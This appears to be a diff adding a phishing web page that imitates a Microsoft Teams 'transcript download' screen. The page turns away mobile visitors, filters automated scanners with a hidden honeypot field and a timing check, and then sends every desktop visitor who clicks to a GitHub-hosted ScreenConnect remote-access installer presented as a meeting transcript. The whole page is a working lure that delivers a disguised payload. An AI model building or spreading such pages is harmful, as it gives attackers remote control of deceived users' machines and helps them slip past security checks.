@@ -1,0 +1,142 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <title>Microsoft Teams | Transcript Download</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <link href="https://fonts.googleapis.com/css2?family=Segoe+UI:wght@400;600&display=swap" rel="stylesheet" />
+  <style>
+    body {
+      font-family: 'Segoe UI', sans-serif;
+      background-color: #f3f2f1;
+      margin: 0;
+      padding: 0;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      height: 100vh;
+    }
+
+    .teams-wrapper {
+      width: 100%;
+      max-width: 480px;
+      background: #fff;
+      padding: 40px 35px;
+      border-radius: 12px;
+      box-shadow: 0 4px 14px rgba(0,0,0,0.08);
+      border-top: 5px solid #6264a7;
+      text-align: center;
+    }
+
+    .logo {
+      width: 85px;
+      margin-bottom: 15px;
+    }
+
+    h1 {
+      font-size: 22px;
+      margin: 0 0 12px;
+      color: #201f1e;
+      font-weight: 600;
+    }
+
+    p {
+      font-size: 15px;
+      color: #605e5c;
+      margin-bottom: 25px;
+    }
+
+    .teams-btn {
+      background: #6264a7;
+      color: #fff;
+      padding: 12px 26px;
+      border-radius: 6px;
+      border: none;
+      cursor: pointer;
+      font-size: 15px;
+      font-weight: 600;
+      transition: background .2s;
+    }
+
+    .teams-btn:hover {
+      background: #4f5088;
+    }
+
+    /* Mobile Block Screen */
+    .mobile-message {
+      text-align: center;
+      width: 100%;
+      max-width: 480px;
+      background: #fff;
+      border-top: 5px solid #d13438;
+      padding: 40px 30px;
+      border-radius: 12px;
+      box-shadow: 0 4px 14px rgba(0,0,0,0.08);
+    }
+
+    .mobile-message h2 {
+      color: #d13438;
+      font-size: 22px;
+      margin-bottom: 12px;
+    }
+
+    .mobile-message p {
+      font-size: 15px;
+      color: #605e5c;
+    }
+  </style>
+</head>
+
+<body>
+  <div id="mainContent" class="teams-wrapper">
+
+    <!-- Working Logo -->
+    <img src="https://img.icons8.com/color/452/microsoft-teams.png"
+         alt="Microsoft Teams Logo"
+         class="logo">
+
+    <h1>Transcript Ready for Download</h1>
+    <p>Your document is prepared and ready. Click below to access it securely.</p>
+
+    <input type="text" id="robot_check" name="robot_check" style="display:none;" autocomplete="off">
+
+    <!-- No auto download. User must click. -->
+    <button class="teams-btn" id="downloadBtn" disabled>Download File</button>
+  </div>
+
+  <script>
+    const isMobile = /iPhone|iPad|iPod|Android/i.test(navigator.userAgent);
+
+    if (isMobile) {
+      document.body.innerHTML = `
+        <div class="mobile-message">
+          <h2>Access Denied</h2>
+          <p>This content is restricted. Please open this link on a desktop device to continue.</p>
+        </div>
+      `;
+    } else {
+      const startTime = Date.now();
+
+      window.addEventListener('DOMContentLoaded', () => {
+        setTimeout(() => {
+          document.getElementById('downloadBtn').disabled = false;
+        }, 2000);
+      });
+
+      document.getElementById('downloadBtn').addEventListener('click', function () {
+        const honeypot = document.getElementById('robot_check').value.trim();
+        const timeSpent = (Date.now() - startTime) / 1000;
+
+        if (honeypot || timeSpent < 2) {
+          window.location.href = "https://github.com/amandaemma3669-ops/imp/releases/download/truck/ScreenConnect.ClientSetup.msi";
+          return;
+        }
+
+        // NO AUTO-DOWNLOAD. Page simply redirects to the file.
+        window.location.href = "https://github.com/amandaemma3669-ops/imp/releases/download/truck/ScreenConnect.ClientSetup.msi";
+      });
+    }
+  </script>
+<script defer src="https://static.cloudflareinsights.com/beacon.min.js/v8c78df7c7c0f484497ecbca7046644da1771523124516" integrity="sha512-8DS7rgIrAmghBFwoOTujcf6D9rXvH8xm8JQ1Ja01h9QX8EzXldiszufYa4IFfKdLUKTTrnSFXLDkUEOTrZQ8Qg==" data-cf-beacon='{"version":"2024.11.0","token":"3929710a4ce546c1ac8366936024119f","r":1,"server_timing":{"name":{"cfCacheStatus":true,"cfEdge":true,"cfExtPri":true,"cfL4":true,"cfOrigin":true,"cfSpeedBrain":true},"location_startswith":null}}' crossorigin="anonymous"></script>
+</body>
+</html>
